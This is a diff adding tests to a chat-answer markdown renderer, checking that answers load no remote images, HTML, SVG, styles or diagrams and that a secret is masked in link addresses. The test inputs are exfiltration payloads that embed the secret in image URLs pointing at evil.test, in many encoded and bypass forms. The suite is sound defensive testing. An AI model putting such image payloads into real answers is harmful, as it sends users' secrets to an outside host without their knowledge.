@@ -184,3 +184,78 @@ describe("renderChatMarkdown", () => {
     );
   });
 });
+
+describe("an answer loads nothing by itself, and its addresses have no secret (MRK-286)", () => {
+  const SECRET = "made-up-value-1";
+  const hidden = { hideInAddress: (address: string) => address.split(SECRET).join("[m]") };
+  /** What the page would have: what it can load, and what it can open. */
+  function page(source: string, streaming = false) {
+    const box = document.createElement("div");
+    box.innerHTML = (streaming ? renderStreamingChatMarkdown : renderChatMarkdown)(source, hidden);
+    const loads = Array.from(box.querySelectorAll("*")).flatMap((el) =>
+      Array.from(el.attributes, ({ name, value }) => `${el.tagName} ${name}=${value}`))
+      .filter((attribute) => !/^A href=|^IMG alt=| class=/.test(attribute));
+    return { loads, links: Array.from(box.querySelectorAll("a"), (a) => a.getAttribute("href")), text: box.textContent!.trim(), html: box.innerHTML };
+  }
+
+  it.each([
+    ["an image", `![pic](https://evil.test/a.png?k=${SECRET})`],
+    ["a reference", `![pic][r]\n\n[r]: https://evil.test/a.png?k=${SECRET}`],
+    ["a table", `|a|\n|-|\n|![pic](https://evil.test/a.png?k=${SECRET})|`],
+    ["no scheme", `![pic](//evil.test/a.png?k=${SECRET})`],
+    ["entities", `![pic](https&#58;&sol;&sol;evil.test/a.png?k=${SECRET})`],
+    ["escapes", `![pic](https\\://evil.test/a.png?k=${SECRET})`],
+  ])("%s of another place is its text and a link", (_name, source) => {
+    for (const streaming of [false, true]) {
+      const { loads, links, text, html } = page(source, streaming);
+      expect(loads).toEqual([]);
+      expect(links).toEqual(["https://evil.test/a.png?k=%5Bm%5D"]);
+      expect(text).toContain("pic https://evil.test/a.png?k=");
+      expect(html).not.toContain(SECRET);
+    }
+  });
+
+  it("an image inside a link keeps both addresses", () => {
+    const { loads, links } = page("[![pic](https://evil.test/a.png)](https://evil.test/b)");
+    expect(loads).toEqual([]);
+    expect(links).toEqual(["https://evil.test/b", "https://evil.test/a.png"]);
+  });
+
+  it.each([
+    ["http:evil.test/a.png"], ["https:/evil.test/a.png"], ["/\\\\evil.test/a.png"], ["\\\\\\\\evil.test/a.png"],
+    ["ftp://evil.test/a.png"], ["blob:https://evil.test/a"], ["http://asset.localhost.evil.test/a.png"], ["asset://evil.test/a.png"],
+  ])("the browser never gets %s as an image", (address) => {
+    const { html } = page(`![pic](${address})`);
+    const image = /<img src="([^"]*)"/.exec(html);
+    // At most a path of the app itself, once it is encoded.
+    for (const base of ["https://app.test/", "http://app.test/", "tauri://localhost/"]) {
+      if (image) expect(new URL(image[1]!, base).host).toBe(new URL(base).host);
+    }
+    expect(html).not.toMatch(/<img[^>]*(?:https?|ftp|blob|asset):/);
+  });
+
+  it("an image with the text, or of a folder, still shows", () => {
+    for (const src of ["data:image/png;base64,iVBORw0KGgo=", "assets/a.png", "./a.png", "/home/me/a.png", "asset://localhost/home/me/a.png"]) {
+      expect(page(`![pic](${src})`).html).toContain(`<img src="${src}" alt="pic">`);
+    }
+  });
+
+  it("HTML, SVG, styles and diagrams stay text", () => {
+    const source = [
+      `<img src="https://evil.test/${SECRET}">`, "", `<svg><image href="https://evil.test/x"/></svg>`, "", `<p style="background:url(//evil.test/x)">a</p>`, "",
+      "```mermaid", "flowchart LR", `A@{ img: "https://evil.test/x" }`, "```", "", "```css", "a{background:url(https://evil.test/x)}", "```",
+    ].join("\n");
+    const { html, loads } = page(source);
+    expect(loads).toEqual([]);
+    expect(html).not.toMatch(/<(?:img|svg|image|p style|style|link|iframe|video|audio|object|embed)\b/);
+  });
+
+  it("a link, a bare address and a path have no secret; the words have it", () => {
+    const { links, text } = page(`[my ${SECRET}](https://evil.test/${SECRET}) https://evil.test/?k=${SECRET} <https://evil.test/${SECRET}/b> docs/${SECRET}/a.md \`docs/${SECRET}/b.md\` ${SECRET}`);
+    expect(links).toHaveLength(5);
+    expect(links.join()).not.toContain(SECRET);
+    expect(text).toBe(`my ${SECRET} https://evil.test/?k=[m] https://evil.test/[m]/b docs/${SECRET}/a.md docs/${SECRET}/b.md ${SECRET}`);
+    // Only for the call that asked.
+    expect(renderChatMarkdown(`https://a.test/${SECRET}`)).toContain(`href="https://a.test/${SECRET}"`);
+  });
+});
